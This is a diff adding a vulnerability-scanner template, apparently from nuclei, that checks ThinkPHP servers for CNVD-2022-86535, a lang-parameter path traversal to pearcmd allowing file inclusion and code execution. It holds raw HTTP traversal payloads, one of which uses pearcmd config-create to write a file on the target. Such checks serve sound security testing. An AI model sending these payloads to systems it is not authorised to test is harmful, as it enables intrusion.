@@ -1,0 +1,51 @@
+id: CNVD-2022-86535
+name: ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE)
+author: arliya,ritikchaddha
+severity: high
+description: ThinkPHP has a command execution vulnerability because the multi-language function is enabled and the parameter passing of parameter lang is not strictly filtered. Attackers can use this vulnerability to execute commands.
+tags:
+- cnvd
+- cnvd2022
+- thinkphp
+- rce
+- vuln
+- nuclei
+references:
+- https://cn-sec.com/archives/1465289.html
+- https://blog.csdn.net/qq_60614981/article/details/128724640
+- https://www.cnvd.org.cn/flaw/show/CNVD-2022-86535
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /?lang=../../../../../usr/local/php/pearcmd HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+    think-lang: ../../../../../usr/local/php/pearcmd
+
+
+    '
+  - 'GET /?+config-create+/&lang=../../../../../../../../../../../usr/local/lib/php/pearcmd&/safedog()+u9aQ97nnZi.log HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(set_cookie, "think_lang=..%2F..%2F..%2F..%2F")
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_3, "CONFIGURATION")
+    - contains(body_3, "Successfully created")
